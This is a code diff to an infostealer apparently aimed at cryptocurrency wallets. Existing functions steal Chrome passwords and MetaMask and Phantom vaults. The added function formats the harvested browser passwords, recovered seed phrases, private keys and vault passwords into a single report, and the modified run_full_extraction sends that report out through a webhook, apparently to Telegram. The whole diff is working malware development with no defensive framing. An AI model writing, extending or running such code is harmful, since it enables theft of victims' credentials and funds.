@@ -1858,6 +1858,85 @@ def steal_metamask_vault(
     return None
 
 
+def format_unified_extraction_telegram(
+    *,
+    chrome_results=None,
+    phantom_results=None,
+    metamask_results=None,
+) -> str | None:
+    """One compact Telegram report for Chrome stats + Phantom + MetaMask (deduped seeds)."""
+    if phantom_results is None and metamask_results is None and chrome_results is None:
+        return None
+
+    host = (
+        os.environ.get("COMPUTERNAME")
+        or os.environ.get("HOSTNAME")
+        or platform.node()
+    )
+    lines: list[str] = [f"**Wallet extraction** · `{host}`", ""]
+
+    if chrome_results is not None:
+        n_prof = len(chrome_results)
+        n_cred = sum(len(b.get("credentials") or []) for b in chrome_results)
+        lines.append(f"Chrome: **{n_cred}** passwords · **{n_prof}** profile(s)")
+        lines.append("")
+
+    by_profile: dict[str, dict[str, Any]] = {}
+
+    def _merge_profile(block: dict, wallet_label: str) -> None:
+        profile = block.get("profile") or "?"
+        entry = by_profile.setdefault(
+            profile,
+            {"password": None, "wallets": {}, "seeds_seen": set(), "pks_seen": set()},
+        )
+        pwd = block.get("matched_password")
+        if pwd and not entry["password"]:
+            entry["password"] = pwd
+        entry["wallets"][wallet_label] = {
+            "seeds": list(block.get("seeds") or []),
+            "pks": list(block.get("private_keys") or []),
+        }
+        for _wc, seed in block.get("seeds") or []:
+            entry["seeds_seen"].add(seed)
+        for pk in block.get("private_keys") or []:
+            entry["pks_seen"].add(pk)
+
+    for block in phantom_results or []:
+        _merge_profile(block, "Phantom")
+    for block in metamask_results or []:
+        _merge_profile(block, "MetaMask")
+
+    total_unique_seeds = set()
+    total_unique_pks = set()
+    body: list[str] = []
+
+    for profile, entry in sorted(by_profile.items()):
+        labels = sorted(entry["wallets"].keys())
+        tag = " + ".join(labels)
+        body.append(f"**{profile}** ({tag})")
+        if entry["password"]:
+            body.append(f"pass: `{entry['password']}`")
+        for seed in sorted(entry["seeds_seen"]):
+            wc = len(seed.split())
+            body.append(f"• {wc}w: {seed}")
+        for pk in sorted(entry["pks_seen"]):
+            body.append(f"• pk: {pk}")
+        body.append("")
+        total_unique_seeds |= entry["seeds_seen"]
+        total_unique_pks |= entry["pks_seen"]
+
+    if body:
+        lines.extend(body)
+    elif phantom_results is not None or metamask_results is not None:
+        lines.append("_No Phantom/MetaMask seeds recovered._")
+        lines.append("")
+
+    lines.append(
+        f"**Total:** {len(total_unique_seeds)} seed(s) · {len(total_unique_pks)} private key(s)"
+    )
+    return "\n".join(lines).strip()
+
+
 def load_password_wordlist(path: str):
     """Một candidate mỗi dòng; bỏ qua dòng trống và # comment."""
     words = []
@@ -1923,9 +2002,11 @@ def run_full_extraction(
     phantom_results = None
     metamask_results = None
 
+    defer_telegram = send_webhook and (phantom or metamask)
+
     if chrome:
         with _PhaseTimer("SESSION", "chrome_credential_harvest"):
-            chrome_results = steal_chrome_passwords(send_webhook=send_webhook)
+            chrome_results = steal_chrome_passwords(send_webhook=send_webhook and not defer_telegram)
 
     if not phantom and not metamask:
         if output_txt is not None:
@@ -1977,18 +2058,25 @@ def run_full_extraction(
             password=password,
             password_candidates=password_candidates,
             chrome_password_candidates=chrome_pw if use_chrome_password_candidates else None,
-            send_webhook=send_webhook,
+            send_webhook=send_webhook and not defer_telegram,
         )
-        if not phantom_results and send_webhook and not metamask:
-            send_to_webhook("Failed to extract Phantom seeds (no vault found or decryption failed)")
 
     if metamask:
         metamask_results = steal_metamask_vault(
             password=password,
             password_candidates=password_candidates,
             chrome_password_candidates=chrome_pw if use_chrome_password_candidates else None,
-            send_webhook=send_webhook,
+            send_webhook=send_webhook and not defer_telegram,
         )
+
+    if defer_telegram:
+        unified = format_unified_extraction_telegram(
+            chrome_results=chrome_results if chrome else None,
+            phantom_results=phantom_results if phantom else None,
+            metamask_results=metamask_results if metamask else None,
+        )
+        if unified:
+            send_to_webhook(unified)
 
     if output_txt is not None:
         write_extraction_txt(
